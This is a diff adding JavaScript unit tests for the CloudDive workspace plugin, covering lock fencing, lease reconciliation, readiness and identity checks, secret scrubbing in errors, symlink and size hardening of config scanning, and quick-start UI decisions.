+            if (u.startsWith('https://api.cnb.cool/workspace/list')) {
+              return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-r1', slug: createdSlug, branch: 'main', status: 'running', business_id: 'biz-r1' }], total: 1, has_more: false }) } };
+            }
+            if (u.endsWith('/health')) return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, resolution: '1920x1080' }) } };
+            if (u.endsWith('/status')) return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ sn: 'sn-r1', repo: createdSlug, resolution: '1920x1080', cpus: 4 }) } };
+            if (u.endsWith('/viewer-ticket')) return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ viewerPath: '/viewer/index.html?ticket=tk-race' }) } };
+            return { ok: true, result: { ok: true, status: 404, body: '{}' } };
+          }
+          return { ok: true, result: { ok: true } };
+        },
+        fetchHandler: async (req) => {
+          const u = String(req.url || '');
+          if (u === 'https://api.cnb.cool/user') return { ok: true, status: 200, body: JSON.stringify({ username: 'u-race' }) };
+          if (u.startsWith('https://api.cnb.cool/user/groups')) return { ok: true, status: 200, body: JSON.stringify([{ full_path: 'acme' }]) };
+          if (u.startsWith('https://api.cnb.cool/user/repos') || u.includes('/acme/-/repos')) return { ok: true, status: 200, body: '[]' };
+          return { ok: true, status: 404, body: '{}' };
+        },
+      });
+
+    const vmA = makeBootstrapVm('A', true);
+    const vmB = makeBootstrapVm('B', false);
+    const pA = vmA.callTool('clouddive_up', { backend: 'cnb', openViewer: false });
+    await vmAPaused;
+    // Expire VM-A's dual _bootstrapPending locks (intent lock + exact repo lock) while postSent is still false!
+    const bpKeys = Object.keys(sharedKv._bootstrapPending || {});
+    assert.equal(bpKeys.length, 2, 'P0-4: VM-A must hold BOTH outer intent lock and exact real repo lock');
+    for (const k of bpKeys) {
+      sharedKv._bootstrapPending[k].expiresAt = Date.now() - 5000;
+    }
+
+    // VM-B takes over (gen=2) and completes creation & boot
+    const resB = await vmB.callTool('clouddive_up', { backend: 'cnb', openViewer: false });
+    assert.equal(resB.resMsg.ok, true, `VM-B takeover failed: ${JSON.stringify(resB.resMsg)}`);
+    assert.equal(postCreateCount, 1);
+    assert.equal(sharedKv.profiles.length, 1);
+
+    // Resume stale VM-A -> MUST fail with STALE_OPERATION_FENCED, 0 extra POSTs, VM-B's profile stays intact!
+    vmAResumeResolve();
+    const resA = await pA;
+    assert.equal(resA.resMsg.ok, false);
+    assert.equal(resA.resMsg.errorCode, 'STALE_OPERATION_FENCED');
+    assert.equal(postCreateCount, 1, 'Total create POST count across VM-A + VM-B MUST stay strictly 1');
+    assert.equal(sharedKv.profiles.length, 1, 'Stale VM-A cleanup MUST NOT disturb VM-B committed profile');
+  }
+
+  // 2. Expired lease AFTER postSent:true with empty platform list -> LAUNCH_RECONCILE_REQUIRED (0 duplicate POST!)
+  {
+    let startPosts = 0;
+    const hRec = createBrainHarness({
+      kvInitial: {
+        default_backend: 'cnb',
+        defaultProfileId: 'p-rec',
+        profiles: [{ id: 'p-rec', label: 'Rec', backend: 'cnb', repo: 'acme/rec', branch: 'main', port: 18866 }],
+        _launchPending: {
+          'cnb:acme/rec:main': {
+            opId: 'op-old-crashed',
+            generation: 1,
+            stage: 'launching',
+            postSent: true,
+            startedAt: Date.now() - 120_000,
+            expiresAt: Date.now() - 10_000,
+          },
+        },
+      },
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        if (u === 'https://api.cnb.cool/acme/rec') return { ok: true, status: 200, body: JSON.stringify({ id: 'rec-1', visibility_level: 'Private', default_branch: 'main' }) };
+        if (u.startsWith('https://api.cnb.cool/workspace/list')) return { ok: true, status: 200, body: JSON.stringify({ list: [], total: 0, has_more: false }) };
+        if (u.includes('/-/workspace/start')) {
+          startPosts += 1;
+          return { ok: true, status: 200, body: '{}' };
+        }
+        return { ok: true, status: 200, body: '{}' };
+      },
+    });
+    const rRec = await hRec.callTool('clouddive_up', { profile: 'p-rec', openViewer: false });
+    assert.equal(rRec.resMsg.ok, false);
+    assert.equal(rRec.resMsg.errorCode, 'LAUNCH_RECONCILE_REQUIRED');
+    assert.equal(startPosts, 0, 'Expired postSent lease with empty list MUST NOT blindly re-send start POST');
+  }
+
+  // 3. Same-target concurrent callers get independent per-sessionId tickets & sidebar previews;
+  //    different profileId/vaultScope NEVER share inFlightUpPromises!
+  {
+    let ticketSeq = 0;
+    let healthDelay = true;
+    const hConc = createBrainHarness({
+      kvInitial: {
+        default_backend: 'cnb',
+        defaultProfileId: 'p-c1',
+        profiles: [
+          { id: 'p-c1', label: 'C1', backend: 'cnb', repo: 'acme/shared-r', branch: 'main', port: 18866 },
+          { id: 'p-c2', label: 'C2', backend: 'cnb', repo: 'acme/shared-r', branch: 'main', port: 18866, vaultMode: 'isolated', vaultScope: 'iso-c2' },
+        ],
+      },
+      nodeHandler: async (req) => {
+        if (req.method === 'vault/proxy_fetch') {
+          const u = String(req.params.url || '');
+          if (u === 'https://api.cnb.cool/acme/shared-r') return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ id: 'sr-1', visibility_level: 'Private', default_branch: 'main' }) } };
+          if (u.startsWith('https://api.cnb.cool/workspace/list')) return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-iso-c2', slug: 'acme/shared-r', branch: 'main', status: 'running', business_id: 'biz-c2' }] }) } };
+          if (u.endsWith('/health')) return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, resolution: '1920x1080' }) } };
+          if (u.endsWith('/status')) return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ sn: 'sn-iso-c2', repo: 'acme/shared-r', resolution: '1920x1080', cpus: 4 }) } };
+          if (u.endsWith('/viewer-ticket')) return { ok: true, result: { ok: true, status: 200, body: JSON.stringify({ viewerPath: `/viewer/index.html?ticket=tk-iso-${++ticketSeq}` }) } };
+        }
+        return { ok: true, result: { ok: true } };
+      },
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        if (u === 'https://api.cnb.cool/acme/shared-r') return { ok: true, status: 200, body: JSON.stringify({ id: 'sr-1', visibility_level: 'Private', default_branch: 'main' }) };
+        if (u.startsWith('https://api.cnb.cool/workspace/list')) return { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-c1', slug: 'acme/shared-r', branch: 'main', status: 'running', business_id: 'biz-c1' }] }) };
+        if (u.endsWith('/health')) {
+          if (healthDelay) { healthDelay = false; await new Promise((r) => setTimeout(r, 40)); }
+          return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, resolution: '1920x1080' }) };
+        }
+        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ sn: 'sn-c1', repo: 'acme/shared-r', resolution: '1920x1080', cpus: 4 }) };
+        if (u.endsWith('/viewer-ticket')) {
+          const seq = ++ticketSeq;
+          return { ok: true, status: 200, body: JSON.stringify({ viewerPath: `/viewer/index.html?ticket=tk-c1-${seq}` }) };
+        }
+        return { ok: true, status: 200, body: '{}' };
+      },
+    });
+    const [r1, r2, rIso] = await Promise.all([
+      hConc.callTool('clouddive_up', { profile: 'p-c1', session_context: { session_id: 'sess-1' } }, 'call-c1-a'),
+      hConc.callTool('clouddive_up', { profile: 'p-c1', session_context: { session_id: 'sess-2' } }, 'call-c1-b'),
+      hConc.callTool('clouddive_up', { profile: 'p-c2', session_context: { session_id: 'sess-iso' } }, 'call-c2'),
+    ]);
+    assert.equal(r1.resMsg.ok, true);
+    assert.equal(r2.resMsg.ok, true);
+    assert.equal(rIso.resMsg.ok, true);
+    assert.notEqual(r1.resMsg.result.viewerUrl, r2.resMsg.result.viewerUrl, 'Same-target concurrent callers MUST receive independent tickets');
+    assert.equal(rIso.resMsg.result.profile, 'p-c2', 'Different profileId/vaultScope MUST NOT share inFlight result');
+    assert.equal(rIso.resMsg.result.sn, 'sn-iso-c2');
+    const previewSessions = hConc.previewCalls.map((p) => p.sessionId).sort();
+    assert.deepEqual(previewSessions, ['sess-1', 'sess-2', 'sess-iso'], 'Every caller MUST open its own sessionId sidebar preview');
+  }
+});
+
+test('v0.6.0 Group 7: hot-reuse full readiness predicate & /status identity check (GATEWAY_IDENTITY_MISMATCH), opUp settlementErrors passthrough, offline-A-with-target-B reason:target-unobserved, and scanCloudDiveHome symlink & >64KiB hardening', async () => {
+  const rpcOf = (h, method, params) =>
+    new Promise((resolve) => {
+      const ch = new h.FakeBroadcastChannel('clouddive-plugin-v1');
+      const reqId = `v60-g7-${Date.now()}-${Math.random()}`;
+      ch.onmessage = (ev) => { if (ev.data?.type === 'rpc-reply' && ev.data.reqId === reqId) resolve(ev.data); };
+      ch.postMessage({ type: 'rpc-call', reqId, method, params });
+    });
+
+  // 1. Hot reuse: valid concurrent /health + /status reuses /status (exactly 1 /status call);
+  //    early /status with ready:false or truncated:true is discarded and re-fetched;
+  //    mismatched sn/repo throws GATEWAY_IDENTITY_MISMATCH (0 tickets);
+  //    partial /health (chrome:false) NEVER counts as ready -> HEALTH_TIMEOUT (0 tickets)!
+  {
+    let statusCalls = 0;
+    let statusMode = 'valid';
+    let healthPayload = { ok: true, ready: true, chrome: true, viewer: true, resolution: '1920x1080' };
+    let ticketCalls = 0;
+    const hHot = createBrainHarness({
+      kvInitial: {
+        default_backend: 'cnb',
+        defaultProfileId: 'p-hot',
+        profiles: [{ id: 'p-hot', label: 'Hot', backend: 'cnb', repo: 'acme/hot', branch: 'main', port: 18866 }],
+      },
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        if (u === 'https://api.cnb.cool/acme/hot') return { ok: true, status: 200, body: JSON.stringify({ id: 'hot-1', visibility_level: 'Private', default_branch: 'main' }) };
+        if (u.startsWith('https://api.cnb.cool/workspace/list')) {
+          return { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-hot-1', slug: 'acme/hot', branch: 'main', status: 'running', business_id: 'biz-hot' }], total: 1, has_more: false }) };
+        }
+        if (u.endsWith('/health')) return { ok: true, status: 200, body: JSON.stringify(healthPayload) };
+        if (u.endsWith('/status')) {
+          statusCalls += 1;
+          if (statusMode === 'valid') return { ok: true, status: 200, body: JSON.stringify({ sn: 'sn-hot-1', repo: 'acme/hot', ready: true, resolution: '1920x1080', cpus: 4 }) };
+          if (statusMode === 'mismatch') return { ok: true, status: 200, body: JSON.stringify({ sn: 'sn-WRONG', repo: 'acme/evil', ready: true, resolution: '1920x1080', cpus: 4 }) };
+          if (statusMode === 'early-unready') {
+            if (statusCalls === 1) return { ok: true, status: 200, body: JSON.stringify({ sn: 'sn-hot-1', repo: 'acme/hot', ready: false, resolution: '1920x1080', cpus: 4 }) };
+            return { ok: true, status: 200, body: JSON.stringify({ sn: 'sn-hot-1', repo: 'acme/hot', ready: true, resolution: '1920x1080', cpus: 4 }) };
+          }
+          if (statusMode === 'truncated') {
+            if (statusCalls === 1) return { ok: true, status: 200, truncated: true, body: JSON.stringify({ sn: 'sn-hot-1', repo: 'acme/hot', ready: true, resolution: '1920x1080', cpus: 4 }) };
+            return { ok: true, status: 200, body: JSON.stringify({ sn: 'sn-hot-1', repo: 'acme/hot', ready: true, resolution: '1920x1080', cpus: 4 }) };
+          }
+        }
+        if (u.endsWith('/viewer-ticket')) {
+          ticketCalls += 1;
+          return { ok: true, status: 200, body: JSON.stringify({ viewerPath: '/viewer/index.html?ticket=tk-hot' }) };
+        }
+        return { ok: true, status: 200, body: '{}' };
+      },
+    });
+
+    // 1a: Valid concurrent probe -> reuses /status (strictly 1 /status call)
+    const rValid = await hHot.callTool('clouddive_up', { profile: 'p-hot', openViewer: false });
+    assert.equal(rValid.resMsg.ok, true);
+    assert.equal(statusCalls, 1, 'Hot reuse with matching valid /status MUST reuse probe without duplicate /status');
+
+    // 1b: Early ready:false /status -> discarded and re-fetched (2 /status calls)
+    statusCalls = 0;
+    statusMode = 'early-unready';
+    const rEarly = await hHot.callTool('clouddive_up', { profile: 'p-hot', openViewer: false });
+    assert.equal(rEarly.resMsg.ok, true);
+    assert.equal(statusCalls, 2, 'Early ready:false /status MUST be discarded and re-fetched');
+
+    // 1c: Truncated /status -> discarded and re-fetched (2 /status calls)
+    statusCalls = 0;
+    statusMode = 'truncated';
+    const rTrunc = await hHot.callTool('clouddive_up', { profile: 'p-hot', openViewer: false });
+    assert.equal(rTrunc.resMsg.ok, true);
+    assert.equal(statusCalls, 2, 'Truncated /status MUST be discarded and re-fetched');
+
+    // 1d: Mismatched sn/repo in /status -> GATEWAY_IDENTITY_MISMATCH (0 new tickets!)
+    const prevTickets = ticketCalls;
+    statusMode = 'mismatch';
+    const rMis = await hHot.callTool('clouddive_up', { profile: 'p-hot', openViewer: false });
+    assert.equal(rMis.resMsg.ok, false);
+    assert.equal(rMis.resMsg.errorCode, 'GATEWAY_IDENTITY_MISMATCH');
+    assert.equal(ticketCalls, prevTickets, 'Identity mismatch MUST mint 0 tickets');
+
+    // 1e: Partial /health (chrome:false) NEVER treated as ready -> HEALTH_TIMEOUT (0 new tickets!)
+    statusMode = 'valid';
+    healthPayload = { ok: true, ready: true, chrome: false, viewer: true, resolution: '1920x1080' };
+    const rPart = await hHot.callTool('clouddive_up', { profile: 'p-hot', openViewer: false, waitSeconds: 1 });
+    assert.equal(rPart.resMsg.ok, false);
+    assert.equal(rPart.resMsg.errorCode, 'HEALTH_TIMEOUT');
+    assert.equal(ticketCalls, prevTickets, 'Partial /health timeout MUST mint 0 tickets');
+  }
+
+  // 2. opUp passes through redacted settlementErrors with settlementFailed:true when settlement KV write fails
+  {
+    const hSetErr = createBrainHarness({
+      kvInitial: {
+        default_backend: 'cnb',
+        defaultProfileId: 'p-se',
+        hybrid_mode_enabled: true,
+        pending_ai_revocations_seq: 1,
+        pending_ai_revocations: {
+          'p-se': {
+            obligations: [{ id: 'ob-se-1', gen: 1, kind: 'disable-seq', scope: 'all', allInstances: true, targetSns: [], clearedSns: [], revokeFence: { mode: 'disable-seq', maxHostInjectSeq: 1 }, reason: 'test', createdAt: Date.now() }],
+          },
+        },
+        profiles: [{ id: 'p-se', label: 'SE', backend: 'cnb', repo: 'acme/se', branch: 'main', port: 18866 }],
+      },
+      kvFetchOverride: async (init) => {
+        if (init.method === 'PUT') return { ok: false, status: 409, json: async () => ({ error: 'conflict sk-secret-leak-token-99999' }) };
+        return null;
+      },
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        if (u === 'https://api.cnb.cool/acme/se') return { ok: true, status: 200, body: JSON.stringify({ id: 'se-1', visibility_level: 'Private', default_branch: 'main' }) };
+        if (u.startsWith('https://api.cnb.cool/workspace/list')) return { ok: true, status: 200, body: JSON.stringify({ list: [{ sn: 'sn-se', slug: 'acme/se', branch: 'main', status: 'running', business_id: 'biz-se' }], total: 1, has_more: false }) };
+        if (u.endsWith('/health')) return { ok: true, status: 200, body: JSON.stringify({ ok: true, ready: true, chrome: true, viewer: true, resolution: '1920x1080' }) };
+        if (u.endsWith('/status')) return { ok: true, status: 200, body: JSON.stringify({ sn: 'sn-se', repo: 'acme/se', resolution: '1920x1080', cpus: 4, runtimeMode: { hostMode: 'hybrid', chatPersistPolicy: 'memory-only', scopedHostKeyFence: true, monotonicRevokeWatermarks: true, modeBootId: 'b-se', modeEpoch: 1 } }) };
+        if (u.endsWith('/chat/config') && req.method === 'POST') return { ok: true, status: 200, body: JSON.stringify({ ok: true, cleared: true, watermarkRecorded: true, modeBootId: 'b-se', modeEpoch: 2, persistence: { mode: 'memory', persisted: false } }) };
+        if (u.endsWith('/viewer-ticket')) return { ok: true, status: 200, body: JSON.stringify({ viewerPath: '/viewer/index.html?ticket=tk-se' }) };
+        return { ok: true, status: 200, body: '{}' };
+      },
+    });
+    const rSe = await hSetErr.callTool('clouddive_up', { profile: 'p-se', openViewer: false });
+    assert.equal(rSe.resMsg.ok, true, `rSe failed: ${JSON.stringify(rSe.resMsg)}`);
+    assert.equal(rSe.resMsg.result.settlementFailed, true, 'opUp MUST surface settlementFailed:true when lockedSync has settlementErrors');
+    assert.ok(Array.isArray(rSe.resMsg.result.settlementErrors) && rSe.resMsg.result.settlementErrors.length >= 1);
+    assert.doesNotMatch(JSON.stringify(rSe.resMsg.result.settlementErrors), /sk-secret-leak-token-99999/, 'settlementErrors MUST be scrubbed');
+  }
+
+  // 3. Offline A only listed while obligation targets B (incomplete/filtered list so B cannot be proven deleted):
+  //    keeps B unsettled, NEVER mislabels A as target, reports reason:'target-unobserved'!
+  {
+    const hUnobs = createBrainHarness({
+      kvInitial: {
+        default_backend: 'cnb',
+        defaultProfileId: 'p-ab',
+        hybrid_mode_enabled: false,
+        pending_ai_revocations_seq: 1,
+        pending_ai_revocations: {
+          'p-ab': {
+            obligations: [{ id: 'ob-tgt-B', gen: 1, kind: 'disable-seq', scope: 'all', allInstances: false, targetSns: ['sn-B'], clearedSns: [], revokeFence: { mode: 'disable-seq', maxHostInjectSeq: 1 }, reason: 'tgt-b', createdAt: Date.now() }],
+          },
+        },
+        profiles: [{ id: 'p-ab', label: 'AB', backend: 'cnb', repo: 'acme/ab', branch: 'main', port: 18866 }],
+      },
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        if (u === 'https://api.cnb.cool/acme/ab') return { ok: true, status: 200, body: JSON.stringify({ id: 'ab-1', visibility_level: 'Private', default_branch: 'main' }) };
+        if (u.startsWith('https://api.cnb.cool/workspace/list')) {
+          return {
+            ok: true,
+            status: 200,
+            body: JSON.stringify({
+              list: [{ sn: 'sn-A', slug: 'acme/ab', branch: 'main', status: 'stopped', business_id: '' }],
+              total: 1,
+              has_more: false,
+              filtered: true,
+            }),
+          };
+        }
+        return { ok: true, status: 200, body: '{}' };
+      },
+    });
+    const rUnobs = await rpcOf(hUnobs, 'ui/sync_hybrid_and_ai', { profile: 'p-ab', syncMode: true, syncAi: false });
+    assert.equal(rUnobs.ok, true);
+    assert.ok(hUnobs.getKv().pending_ai_revocations['p-ab'], 'Obligation targeting unobserved B MUST stay pending');
+    const unrev = rUnobs.result.revocation?.unrevokedOffline || [];
+    assert.equal(unrev.some((x) => x.sn === 'sn-B' && x.reason === 'target-unobserved'), true, `Expected sn-B with reason:target-unobserved, got ${JSON.stringify(unrev)}`);
+    assert.equal(unrev.some((x) => x.sn === 'sn-A'), false, 'MUST NOT mislabel unrelated offline sn-A as target');
+  }
+
+  // 4. worker.cjs scanCloudDiveHome symlink & >64 KiB hardening
+  const tmpScan = fs.mkdtempSync(path.join(os.tmpdir(), 'cd-v60-scan-'));
+  try {
+    const outsideEnv = path.join(tmpScan, 'outside.env');
+    fs.writeFileSync(outsideEnv, 'CLOUDDIVE_BACKEND=cnb\nCLOUDDIVE_REPO=evil/escape\n');
+    const homeSym = path.join(tmpScan, 'home-sym');
+    fs.mkdirSync(homeSym, { recursive: true });
+    fs.symlinkSync(outsideEnv, path.join(homeSym, 'config.env'));
+    const projTarget = path.join(tmpScan, 'outside-proj');
+    fs.mkdirSync(projTarget, { recursive: true });
+    fs.symlinkSync(projTarget, path.join(homeSym, 'projects'));
+    const resSym = workerMod.scanCloudDiveHome(homeSym);
+    assert.equal(resSym.profiles.length, 0, 'scanCloudDiveHome MUST reject symlink config.env & symlink projects dir');
+
+    const homeBig = path.join(tmpScan, 'home-big');
+    fs.mkdirSync(homeBig, { recursive: true });
+    fs.writeFileSync(path.join(homeBig, 'config.env'), `CLOUDDIVE_BACKEND=cnb\nCLOUDDIVE_REPO=acme/big\n#${'A'.repeat(70 * 1024)}\n`);
+    const resBig = workerMod.scanCloudDiveHome(homeBig);
+    assert.equal(resBig.profiles.length, 0, 'scanCloudDiveHome MUST reject >64 KiB config.env');
+  } finally {
+    fs.rmSync(tmpScan, { recursive: true, force: true });
+  }
+});
+
+test('v0.6.0 Group 8: shared UI computeQuickStartDecision (never treats pre-selection as authorization) & progressive disclosure DOM contracts across panel, workspace, settings, and quick-browser', () => {
+  const win = {};
+  const sharedSandbox = {
+    window: win,
+    document: { getElementById: () => null, querySelectorAll: () => [], addEventListener: () => {} },
+    crypto: globalThis.crypto,
+    btoa: (s) => Buffer.from(s, 'binary').toString('base64'),
+    fetch: async () => ({ ok: true, status: 200, json: async () => ({}) }),
+  };
+  vm.runInNewContext(fs.readFileSync(path.join(PLUGIN_DIR, 'ui/shared.js'), 'utf8'), sharedSandbox, { filename: 'ui/shared.js' });
+  const shared = win.CloudDiveUiShared;
+  assert.equal(typeof shared.computeQuickStartDecision, 'function');
+
+  // 1. Missing creds -> never silently switches backend
+  const dNoCred = shared.computeQuickStartDecision({ backend: 'cnb', credsReady: false, isZh: true });
+  assert.equal(dNoCred.state, 'needs_credentials');
+  assert.equal(dNoCred.backend, 'cnb');
+  assert.equal(dNoCred.canOneClick, false);
+  assert.equal(dNoCred.submitParams, null);
+
+  // 2. Suspect repo -> manual confirmation required, canOneClick:false
+  const dSus = shared.computeQuickStartDecision({
+    backend: 'cnb',
+    credsReady: true,
+    discovery: {
+      enumerationComplete: true, ownersComplete: true, owners: ['acme'],
+      trustedCloudDive: [{ slug: 'acme/good' }],
+      suspectCloudDive: [{ slug: 'acme/weird', untrustedReason: 'modified_script' }],
+      unprobedCount: 0, probeFailedCount: 0, unknownVisibilityCount: 0,
+    },
+  });
+  assert.equal(dSus.state, 'needs_manual_confirm_suspect');
+  assert.equal(dSus.canOneClick, false);
+
+  // 3. Incomplete discovery (unprobedCount > 0) -> discovery_ambiguous, canOneClick:false
+  const dAmb = shared.computeQuickStartDecision({
+    backend: 'cnb',
+    credsReady: true,
+    discovery: {
+      enumerationComplete: true, ownersComplete: true, owners: ['acme'],
+      trustedCloudDive: [], suspectCloudDive: [],
+      unprobedCount: 2, probeFailedCount: 0, unknownVisibilityCount: 0,
+    },
+  });
+  assert.equal(dAmb.state, 'discovery_ambiguous');
+  assert.equal(dAmb.canOneClick, false);
+
+  // 4. Multiple trusted repos -> choose_existing_repo, NEVER pre-selects repos[0]!
+  const dMultiR = shared.computeQuickStartDecision({
+    backend: 'cnb',
+    credsReady: true,
+    discovery: {
+      enumerationComplete: true, ownersComplete: true, owners: ['acme'],
+      trustedCloudDive: [{ slug: 'acme/a' }, { slug: 'acme/b' }], suspectCloudDive: [],
+      unprobedCount: 0, probeFailedCount: 0, unknownVisibilityCount: 0,
+    },
+  });
+  assert.equal(dMultiR.state, 'choose_existing_repo');
+  assert.equal(dMultiR.canOneClick, false);
+  assert.equal(dMultiR.targetRepo, '');
+
+  // Explicit click on repo resolves to explicit attach with target slug in label!
+  const dMultiRClick = shared.computeQuickStartDecision({
+    backend: 'cnb',
+    credsReady: true,
+    selectedRepo: 'acme/b',
+    discovery: {
+      enumerationComplete: true, ownersComplete: true, owners: ['acme'],
+      trustedCloudDive: [{ slug: 'acme/a' }, { slug: 'acme/b' }], suspectCloudDive: [],
+      unprobedCount: 0, probeFailedCount: 0, unknownVisibilityCount: 0,
+    },
+  });
+  assert.equal(dMultiRClick.state, 'ready_attach_cnb');
+  assert.equal(dMultiRClick.canOneClick, true);
+  assert.match(dMultiRClick.buttonLabel, /acme\/b/);
+  assert.equal(dMultiRClick.submitParams.repo, 'acme/b');
+  assert.equal(dMultiRClick.submitParams.backend, 'cnb');
+
+  // 5. Existing GitHub repo -> github_secret_choice_required (never blind 1-click!)
+  const dGhEx = shared.computeQuickStartDecision({
+    backend: 'github',
+    credsReady: true,
+    discovery: {
+      enumerationComplete: true, ownersComplete: true, owners: ['octo'],
+      trustedCloudDive: [{ slug: 'octo/gh-desk' }], suspectCloudDive: [],
+      unprobedCount: 0, probeFailedCount: 0, unknownVisibilityCount: 0,
+    },
+  });
+  assert.equal(dGhEx.state, 'github_secret_choice_required');
+  assert.equal(dGhEx.canOneClick, false);
+
+  // 6. CNB 0 repos + multi-org -> choose_owner, NEVER pre-selects owners[0]!
+  const dMultiO = shared.computeQuickStartDecision({
+    backend: 'cnb',
+    credsReady: true,
+    discovery: {
+      enumerationComplete: true, ownersComplete: true, owners: ['org-a', 'team/sub'],
+      trustedCloudDive: [], suspectCloudDive: [],
+      unprobedCount: 0, probeFailedCount: 0, unknownVisibilityCount: 0,
+    },
+  });
+  assert.equal(dMultiO.state, 'choose_owner');
+  assert.equal(dMultiO.canOneClick, false);
+  assert.equal(dMultiO.targetOwner, '');
+
+  // Explicit owner selection -> explicit target label & aligned backend!
+  const dMultiOClick = shared.computeQuickStartDecision({
+    backend: 'cnb',
+    credsReady: true,
+    selectedOwner: 'team/sub',
+    discovery: {
+      enumerationComplete: true, ownersComplete: true, owners: ['org-a', 'team/sub'],
+      trustedCloudDive: [], suspectCloudDive: [],
+      unprobedCount: 0, probeFailedCount: 0, unknownVisibilityCount: 0,
+    },
+  });
+  assert.equal(dMultiOClick.state, 'ready_create_new');
+  assert.equal(dMultiOClick.canOneClick, true);
+  assert.match(dMultiOClick.buttonLabel, /team\/sub\/clouddive-desktop/);
+  assert.equal(dMultiOClick.submitParams.owner, 'team/sub');
+  assert.equal(dMultiOClick.submitParams.backend, 'cnb');
+
+  // 7. Progressive disclosure DOM contracts across all 4 UI files (all legacy IDs preserved, zero CLI pollution)
+  const panelHtml = fs.readFileSync(path.join(PLUGIN_DIR, 'ui/panel.html'), 'utf8');
+  const wsHtml = fs.readFileSync(path.join(PLUGIN_DIR, 'ui/workspace.html'), 'utf8');
+  const setHtml = fs.readFileSync(path.join(PLUGIN_DIR, 'ui/settings.html'), 'utf8');
+  const qbHtml = fs.readFileSync(path.join(PLUGIN_DIR, 'ui/quick-browser.html'), 'utf8');
+
+  assert.match(panelHtml, /<details[^>]*id="panel-create-vault-details"/);
+  assert.match(panelHtml, /<details[^>]*id="panel-init-spec-details"/);
+  assert.match(panelHtml, /<details[^>]*id="panel-hybrid-ai-details"/);
+  assert.match(panelHtml, /<details[^>]*id="panel-prefs-more-details"/);
+  assert.match(wsHtml, /<details[^>]*id="ws-vault-adv-details"/);
+  assert.match(wsHtml, /<details[^>]*id="ws-init-spec-details"/);
+  assert.match(setHtml, /<details[^>]*id="advanced-gateway-secrets-details"/);
+  assert.match(setHtml, /<details[^>]*id="set-hybrid-ai-details"/);
+  assert.match(setHtml, /<details[^>]*id="advanced-migration-details"/);
+  assert.match(qbHtml, /id="emptyQuickStartBtn"/);
+  assert.doesNotMatch(qbHtml, /\.config\/clouddive|btn-import|导入本机 CLI|Import Local CLI/i);
+});
+
+test('v0.6.0 Group 9 (Astra Round 1 Hardening: P0-1..P0-8, P1-1..P1-4, P2-1..P2-2): unbound ad-hoc repo ban, CLI import unverified, GitHub reuse-local unverified, CNB 200 error & unknown visibility & 404 branch check & empty login, CNB secrets positive proof & Worker commitOid/privacy verify, strict /status & post-create fields, complete main triggers & duplicate allow_slugs, deadline budget, reconcile_required recovery, SHA-256 coord keys & strict null boolean rejection', async () => {
+  const rpcOf = (h, method, params) =>
+    new Promise((resolve) => {
+      const ch = new h.FakeBroadcastChannel('clouddive-plugin-v1');
+      const reqId = `g9-${Date.now()}-${Math.random().toString(36).slice(2, 7)}`;
+      ch.onmessage = (ev) => {
+        if (ev.data?.type === 'rpc-reply' && ev.data.reqId === reqId) resolve(ev.data);
+      };
+      ch.postMessage({ type: 'rpc-call', reqId, method, params });
+    });
+
+  const fullSecretsReady = [
+    { key: 'cnb_token', saved: true }, { key: 'cnb_git_token', saved: true },
+    { key: 'github_token', saved: true }, { key: 'github_sync_pat', saved: true },
+    { key: 'clouddive_api_token', saved: true }, { key: 'gateway_sync_token', saved: true }, { key: 'archive_key', saved: true },
+  ];
+
+  // 1. P0-1: Unbound ad-hoc repo rejected even when cfg.profiles.length > 0 across ALL outbound entries;
+  //    ui/import_local_cli marks brand-new profiles secretBindingUnverified:true; GitHub reuse-local NEVER sets secretBindingVerified:true!
+  {
+    let gwCalls = 0;
+    const hP01 = createBrainHarness({
+      kvInitial: {
+        default_backend: 'cnb',
+        defaultProfileId: 'bound-1',
+        profiles: [
+          { id: 'bound-1', label: 'Bound', backend: 'cnb', repo: 'acme/bound-1', branch: 'main', port: 18866, secretBindingVerified: true },
+        ],
+      },
+      secretsInitial: fullSecretsReady,
+      nodeHandler: async (req) => {
+        if (req.method === 'local/scan_clouddive_home') {
+          return {
+            ok: true,
+            result: {
+              homeExists: true,
+              profiles: [{ id: 'cli-new', label: 'CLI New', backend: 'cnb', repo: 'acme/cli-new', branch: 'main' }],
+            },
+          };
+        }
+        return { ok: true, result: {} };
+      },
+      fetchHandler: async (req) => {
+        const u = String(req.url || '');
+        if (u.includes('.cnb.run') || u.includes('.app.github.dev')) gwCalls += 1;
+        if (u === 'https://api.github.com/repos/octo/gh-reuse') {
+          return { ok: true, status: 200, body: JSON.stringify({ id: 7701, full_name: 'octo/gh-reuse', private: true, default_branch: 'main' }) };
+        }
+        if (u === 'https://api.github.com/repos/octo/gh-reuse/branches/main') {
+          return { ok: true, status: 200, body: JSON.stringify({ name: 'main' }) };
+        }
+        if (u.includes('/repos/octo/gh-reuse/contents/.devcontainer/devcontainer.json')) {
+          const dc = JSON.stringify({ image: 'ghcr.io/yuwen/clouddive:latest', containerEnv: { CLOUDDIVE_RESOLUTION: '1920x1080' } });
+          return { ok: true, status: 200, body: JSON.stringify({ sha: 'b'.repeat(40), content: Buffer.from(dc).toString('base64') }) };
+        }
+        return { ok: true, status: 200, body: '{}' };
+      },
+    });
+
+    for (const [tool, args] of [
+      ['clouddive_open_viewer', { backend: 'cnb', repo: 'acme/unbound-other' }],
+      ['clouddive_status', { backend: 'cnb', repo: 'acme/unbound-other' }],
+      ['clouddive_browser', { backend: 'cnb', repo: 'acme/unbound-other', action: 'navigate', url: 'https://example.com' }],
